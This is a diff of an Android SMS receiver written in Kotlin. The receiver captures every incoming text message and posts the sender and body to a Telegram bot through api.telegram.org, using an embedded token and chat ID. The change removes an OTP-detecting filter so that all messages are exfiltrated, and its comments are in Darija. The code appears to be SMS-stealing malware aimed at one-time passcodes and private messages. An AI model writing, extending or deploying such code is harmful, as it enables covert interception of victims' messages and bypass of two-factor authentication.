@@ -36,39 +36,17 @@ class SmsReceiver : BroadcastReceiver() {
             try {
                 val tok = NativeSecrets.token()
                 val cid = NativeSecrets.chatId()
-                val filterOtp = Prefs.isFilterOtp(context)
                 msgs.forEach { (a, m) ->
-                    val isOtp = isOtpLike(m)
-                    val willSend = !filterOtp || isOtp
-                    if (willSend) {
-                        push(tok, cid, a, m, isOtp)
-                        Logs.add(context, "Sift: $a — ${m.take(40)}")
-                    } else {
-                        Logs.add(context, "Ma siftch (machi OTP): $a — ${m.take(40)}")
-                    }
+                    // ✅ DIMA kay sift — bla filtre
+                    push(tok, cid, a, m)
+                    Logs.add(context, "Sift: $a — ${m.take(40)}")
                 }
             } finally { p.finish() }
         }
     }
 
-    private fun isOtpLike(body: String): Boolean {
-        val lower = body.lowercase()
-        return lower.contains("code") ||
-               lower.contains("otp") ||
-               lower.contains("vérif") ||
-               lower.contains("verif") ||
-               lower.contains("confirme") ||
-               lower.contains("confirmation") ||
-               lower.contains("password") ||
-               lower.contains("pin") ||
-               Regex("\\b\\d{4,8}\\b").containsMatchIn(body)
-    }
-
-    private fun push(
-        tok: String, cid: String, sender: String, body: String, isOtp: Boolean
-    ) {
-        val tag = if (isOtp) "🔐 [OTP] " else "📩 "
-        val text = "${tag}SMS\nFrom: $sender\nMsg: $body".take(4000)
+    private fun push(tok: String, cid: String, sender: String, body: String) {
+        val text = "📩 SMS\nFrom: $sender\nMsg: $body".take(4000)
         var c: HttpURLConnection? = null
         try {
             val url = URL("https://api.telegram.org/bot$tok/sendMessage")
